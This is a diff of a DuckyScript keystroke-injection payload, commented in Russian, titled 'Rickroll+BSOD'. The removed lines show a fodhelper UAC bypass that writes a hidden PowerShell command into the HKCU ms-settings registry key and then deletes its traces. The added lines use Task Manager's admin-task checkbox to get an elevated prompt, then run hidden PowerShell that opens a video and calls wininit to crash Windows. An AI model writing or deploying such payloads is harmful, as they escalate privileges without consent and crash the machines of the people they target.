@@ -1,23 +1,32 @@
-REM Сначала открываем обычный cmd (не администратора)
+REM Title: Rickroll+BSOD (UAC Bypass via Taskmgr)
+REM Target: Windows 10/11 (пользователь должен быть в группе администраторов)
+REM Примечание: wininit на Win11 часто не приводит к синему экрану, скрипт может просто воспроизвести видео
+
+DELAY 1000
+
+REM === 1. Использование диспетчера задач для обхода UAC и получения прав администратора ===
 GUI r
 DELAY 500
+STRING taskmgr
+ENTER
+DELAY 1500
+
+REM Открываем "Файл -> Новая задача"
+ALT f
+DELAY 300
+n
+DELAY 500
 STRING cmd
-ENTER
-DELAY 800
+DELAY 300
 
-REM Записываем в реестр команду, которую нужно выполнить (здесь для примера открываем PowerShell)
-STRING reg add HKCU\Software\Classes\ms-settings\Shell\Open\command /ve /t REG_SZ /d "powershell.exe -w hidden -Command \"ваша команда\"" /f
+REM Переходим к флажку "Создать задачу с правами администратора" и ставим его
+TAB
+DELAY 200
+SPACE
+DELAY 200
 ENTER
-DELAY 500
-STRING reg add HKCU\Software\Classes\ms-settings\Shell\Open\command /v DelegateExecute /t REG_SZ /f
-ENTER
-DELAY 500
+DELAY 1000
 
-REM Запускаем fodhelper, он автоматически повысит права и выполнит нашу команду
-STRING C:\Windows\System32\fodhelper.exe
-ENTER
-DELAY 2000
-
-REM Не забудьте очистить следы (опционально)
-STRING reg delete HKCU\Software\Classes\ms-settings /f
+REM === 2. Выполнение исходной команды в cmd с правами администратора ===
+STRING powershell -w hidden "start https://H4K0N42.github.io/nggyu/video.webm; timeout /NOBREAK /t 20; wininit"
 ENTER
